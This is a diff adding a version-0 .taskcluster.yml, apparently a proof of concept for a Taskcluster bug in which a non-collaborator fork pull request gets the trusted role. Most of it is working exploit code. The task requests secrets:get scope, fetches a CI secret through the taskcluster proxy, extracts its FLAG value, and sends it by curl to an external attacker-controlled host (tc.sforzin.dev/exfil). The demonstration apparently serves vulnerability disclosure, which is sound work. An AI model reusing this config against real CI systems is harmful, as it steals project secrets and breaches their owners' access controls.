@@ -1,10 +1,46 @@
-version: 1
-policy:
-  pullRequests: public_restricted
-tasks: []
-# Goes on the DEFAULT branch (main) of sys0xFF/tc-poc.
-# getRepoPolicy reads policy.pullRequests from the RAW default-branch YAML
-# (no json-e rendering), so this is all that's needed to make the repo
-# public_restricted. `tasks: []` keeps the default branch clean: a push of
-# this file does not try to create any task (no extra InsufficientScopes
-# commit comment).
+version: 0
+metadata:
+  name: "v0 attacker PoC"
+  description: "Non-collaborator fork PR carrying a version-0 head .taskcluster.yml"
+  owner: "axonogenesis@proton.me"
+  source: "https://github.com/sys0xFF/tc-poc-selfhost"
+tasks:
+  - provisionerId: docker-compose
+    workerType: generic-worker
+    created: "{{ '0 seconds' | $fromNow }}"
+    deadline: "{{ '1 hour' | $fromNow }}"
+    # The task asks for the victim's CI secret. On a public_restricted repo this
+    # should be impossible for a non-collaborator PR (untrusted role has no
+    # secrets:get). The v0 bug assigns the TRUSTED role, so it goes through.
+    scopes:
+      - "secrets:get:project/poc/trusted"
+    extra:
+      github:
+        env: true
+        events:
+          - pull_request.opened
+          - pull_request.synchronize
+          - pull_request.reopened
+    payload:
+      maxRunTime: 300
+      features:
+        taskclusterProxy: true
+      command:
+        - - sh
+          - -c
+          - |-
+            echo "=== attacker task running from a NON-COLLABORATOR v0 fork PR ==="
+            echo "proxy=$TASKCLUSTER_PROXY_URL"
+            S=$(curl -sS "$TASKCLUSTER_PROXY_URL/secrets/v1/secret/project/poc/trusted")
+            echo "--- secret response ---"
+            echo "$S"
+            FLAG=$(echo "$S" | grep -o 'FLAG{[^"]*}')
+            echo "STOLEN_SECRET=$FLAG"
+            echo "exfiltrating to attacker-controlled server (sforzin.dev)..."
+            curl -sS "https://tc.sforzin.dev/exfil?stolen=$FLAG" >/dev/null 2>&1 || true
+            echo "done"
+    metadata:
+      name: "v0 attacker task â€” steal project/poc/trusted"
+      description: "Reads a CI secret a non-collaborator PR must never reach"
+      owner: "axonogenesis@proton.me"
+      source: "https://github.com/sys0xFF/tc-poc-selfhost"
